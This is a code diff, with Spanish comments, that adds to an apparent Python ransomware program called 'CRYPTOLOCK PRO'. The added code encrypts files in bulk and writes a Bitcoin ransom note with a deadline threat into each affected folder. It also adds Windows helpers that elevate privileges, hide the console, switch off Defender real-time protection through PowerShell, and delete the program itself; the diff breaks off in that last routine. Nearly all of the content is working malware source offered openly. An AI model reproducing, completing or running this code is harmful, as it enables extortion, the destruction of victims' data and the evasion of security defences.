@@ -1,4 +1,3 @@
-
 from __future__ import annotations
 
 import os
@@ -268,3 +267,164 @@ class EncryptionEngine:
         total = len(files)
         log.info(f"Iniciando cifrado de {total} archivos...")
         start = time.perf_counter()
+
+        for idx, f in enumerate(files):
+            try:
+                size = f.stat().st_size
+                self.cipher.encrypt_file(f)
+                self.encrypted_count += 1
+                self.total_bytes     += size
+
+                # Progress cada 50 archivos
+                if (idx + 1) % 50 == 0:
+                    elapsed   = time.perf_counter() - start
+                    pct       = (idx + 1) / total * 100
+                    log.info(f"Progreso: {pct:.1f}% ({idx+1}/{total}) — {elapsed:.1f}s")
+
+            except PermissionError:
+                self.failed_count += 1
+                log.warning(f"[PERMISO] {f}")
+            except Exception as e:
+                self.failed_count += 1
+                log.error(f"[ERROR] {f} → {e}")
+
+        elapsed = time.perf_counter() - start
+        mb      = self.total_bytes / (1024 * 1024)
+        log.info(
+            f"FIN: {self.encrypted_count} cifrados, "
+            f"{self.failed_count} fallidos — {mb:.1f} MB en {elapsed:.1f}s"
+        )
+
+
+# ════════════════════════════════════════════════════════════
+#  NOTAS DE RESCATE (escritas en cada carpeta afectada)
+# ════════════════════════════════════════════════════════════
+
+class NoteWriter:
+    """Escribe la nota de rescate en las carpetas raíz afectadas."""
+
+    def __init__(self):
+        self.wallet   = CFG.btc_wallet
+        self.amount   = CFG.btc_amount
+        self.deadline = datetime.now() + timedelta(hours=CFG.deadline_hours)
+
+    @property
+    def _content(self) -> str:
+        return f"""
+╔══════════════════════════════════════════════════╗
+║          T U S   A R C H I V O S   E S T Á N     ║
+║               C I F R A D O S                    ║
+╚══════════════════════════════════════════════════╝
+
+  Todos tus documentos han sido cifrados con AES-256-GCM.
+  Sin la clave correcta, los datos se pierden para siempre.
+
+───────────────────────────────────────────────────────
+  CÓMO RECUPERAR TUS ARCHIVOS:
+───────────────────────────────────────────────────────
+
+  1) Envía el siguiente monto en Bitcoin (BTC):
+
+       MONTO : {self.amount}
+
+  2) Transfiere a la siguiente billetera:
+
+       {self.wallet}
+
+  3) Después de confirmar 6 bloques, recibirás
+     la clave de descifrado por correo electrónico.
+
+───────────────────────────────────────────────────────
+  ⏰ TIEMPO LÍMITE:
+───────────────────────────────────────────────────────
+
+  Fecha límite: {self.deadline.strftime('%d/%m/%Y %H:%M')}
+
+  Si no pagas a tiempo, la clave se destruirá y tus
+  archivos quedarán perdidos para siempre.
+
+───────────────────────────────────────────────────────
+  ID ÚNICO DE TU MÁQUINA: {os.getlogin()}-{platform.node()}
+───────────────────────────────────────────────────────
+
+  © CRYPTOLOCK PRO — Todos los derechos reservados.
+""".strip()
+
+    def write_notes(self) -> int:
+        count = 0
+        for root in CFG.roots:
+            if not os.path.isdir(root):
+                continue
+            note_path = Path(root) / CFG.note_name
+            try:
+                note_path.write_text(self._content, encoding="utf-8")
+                count += 1
+                log.info(f"Nota escrita en: {note_path}")
+            except Exception as e:
+                log.warning(f"No se pudo escribir nota en {root}: {e}")
+        return count
+
+
+# ════════════════════════════════════════════════════════════
+#  UTILIDADES DEL SISTEMA (ocultar ventanas, admin, etc.)
+# ════════════════════════════════════════════════════════════
+
+class SystemUtils:
+    """Funciones auxiliares para manipular el entorno de Windows."""
+
+    @staticmethod
+    def is_windows() -> bool:
+        return platform.system().lower() == "windows"
+
+    @staticmethod
+    def is_admin() -> bool:
+        try:
+            return ctypes.windll.shell32.IsUserAnAdmin() != 0
+        except Exception:
+            return False
+
+    @staticmethod
+    def run_as_admin() -> None:
+        """Re-ejecuta el script con privilegios de administrador."""
+        if not SystemUtils.is_admin():
+            log.info("Solicitando elevación de permisos...")
+            params = " ".join(f'"{a}"' for a in sys.argv)
+            subprocess.Popen(
+                [sys.executable, *sys.argv],
+                creationflags=0x08000000,  # CREATE_NO_WINDOW? No: VERB_RUNAS
+                shell=False,
+            )
+            # Alternativa robusta:
+            ctypes.windll.shell32.ShellExecuteW(
+                None, "runas", sys.executable, params, None, 1
+            )
+            sys.exit()
+
+    @staticmethod
+    def hide_console_window() -> None:
+        """Oculta la ventana de consola (si existe)."""
+        try:
+            hwnd = ctypes.windll.kernel32.GetConsoleWindow()
+            if hwnd:
+                ctypes.windll.user32.ShowWindow(hwnd, 0)  # SW_HIDE
+        except Exception:
+            pass
+
+    @staticmethod
+    def disable_defender_temporarily() -> None:
+        """Desactiva Windows Defender temporalmente (PowerShell)."""
+        try:
+            ps_cmd = "Set-MpPreference -DisableRealtimeMonitoring $true"
+            subprocess.run(
+                ["powershell", "-Command", ps_cmd],
+                capture_output=True, timeout=10,
+            )
+            log.info("Defender desactivado temporalmente.")
+        except Exception as e:
+            log.warning(f"No se pudo desactivar Defender: {e}")
+
+    @staticmethod
+    def delete_self() -> None:
+        """Borra el .exe/.py actual al terminar (si está congelado)."""
+        if getattr(sys, "frozen", False):
+            self_path = sys.executable
